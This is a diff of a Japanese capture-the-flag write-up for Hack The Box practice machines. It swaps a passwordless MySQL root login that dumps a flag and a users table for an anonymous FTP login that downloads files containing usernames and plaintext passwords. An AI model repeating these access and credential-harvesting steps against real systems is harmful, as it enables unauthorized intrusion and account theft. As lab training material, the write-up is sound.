@@ -6,7 +6,8 @@
 
 ## port scan
 
-#ポート3306 は #MySQL サーバのようだ。
+#ポート21 は #FTP サーバ、
+#ポート80 は #httpd 
 
 ```text
 ┌──(kali㉿kali)-[~/htb/Crocodile]
@@ -49,71 +50,56 @@ Nmap done: 1 IP address (1 host up) scanned in 23.66 seconds
 
 ## Access
 
+FTPに繋いでみる。
 
 ```text
-$mysql -u root -h 10.129.182.210
+┌──(kali㉿kali)-[~/htb/Crocodile]
+└─$ ftp crocodile.htb                                                                                                            130 ⨯
+Connected to crocodile.htb.
+220 (vsFTPd 3.0.3)
+Name (crocodile.htb:kali): anonymous
+230 Login successful.
+Remote system type is UNIX.
+Using binary mode to transfer files.
 
-MariaDB [(none)]> show databases;
-+--------------------+
-| Database           |
-+--------------------+
-| htb                |
-| information_schema |
-| mysql              |
-| performance_schema |
-+--------------------+
-4 rows in set (0.082 sec)
+ftp> ls
+200 PORT command successful. Consider using PASV.
+150 Here comes the directory listing.
+-rw-r--r--    1 ftp      ftp            33 Jun 08 10:58 allowed.userlist
+-rw-r--r--    1 ftp      ftp            62 Apr 20  2021 allowed.userlist.passwd
+226 Directory send OK.
 
-MariaDB [(none)]>
-MariaDB [(none)]> show databases;
-+--------------------+
-| Database           |
-+--------------------+
-| htb                |
-| information_schema |
-| mysql              |
-| performance_schema |
-+--------------------+
-4 rows in set (0.080 sec)
+ftp> get allowed.userlist
+local: allowed.userlist remote: allowed.userlist
+200 PORT command successful. Consider using PASV.
+150 Opening BINARY mode data connection for allowed.userlist (33 bytes).
+226 Transfer complete.
+33 bytes received in 0.00 secs (12.9372 kB/s)
 
-MariaDB [(none)]> use htb;
-Reading table information for completion of table and column names
-You can turn off this feature to get a quicker startup with -A
-
-Database changed
-MariaDB [htb]> show tables;
-+---------------+
-| Tables_in_htb |
-+---------------+
-| config        |
-| users         |
-+---------------+
-2 rows in set (0.080 sec)
-
-MariaDB [htb]> select * from config;
-+----+-----------------------+----------------------------------+
-| id | name                  | value                            |
-+----+-----------------------+----------------------------------+
-|  1 | timeout               | 60s                              |
-|  2 | security              | default                          |
-|  3 | auto_logon            | false                            |
-|  4 | max_size              | 2M                               |
-|  5 | flag                  | 7b4bec00d1a39e3dd4e021ec3d915da8 |
-|  6 | enable_uploads        | false                            |
-|  7 | authentication_method | radius                           |
-+----+-----------------------+----------------------------------+
-7 rows in set (0.080 sec)
-
-MariaDB [htb]> select * from users;
-+----+----------+------------------+
-| id | username | email            |
-+----+----------+------------------+
-|  1 | admin    | admin@sequel.htb |
-|  2 | lara     | lara@sequel.htb  |
-|  3 | sam      | sam@sequel.htb   |
-|  4 | mary     | mary@sequel.htb  |
-+----+----------+------------------+
-4 rows in set (0.080 sec)
+ftp> get allowed.userlist.passwd
+local: allowed.userlist.passwd remote: allowed.userlist.passwd
+200 PORT command successful. Consider using PASV.
+150 Opening BINARY mode data connection for allowed.userlist.passwd (62 bytes).
+226 Transfer complete.
+62 bytes received in 0.00 secs (34.8572 kB/s)
 
 ```
 
+リストの中身をチェックする。
+
+```text
+┌──(kali㉿kali)-[~/htb/Crocodile]
+└─$ cat allowed.userlist
+aron
+pwnmeow
+egotisticalsw
+admin
+  
+┌──(kali㉿kali)-[~/htb/Crocodile]
+└─$ cat allowed.userlist.passwd 
+root
+Supersecretpassword1
+@BaASD&9032123sADS
+rKXM59ESxesUFHAd
+
+```
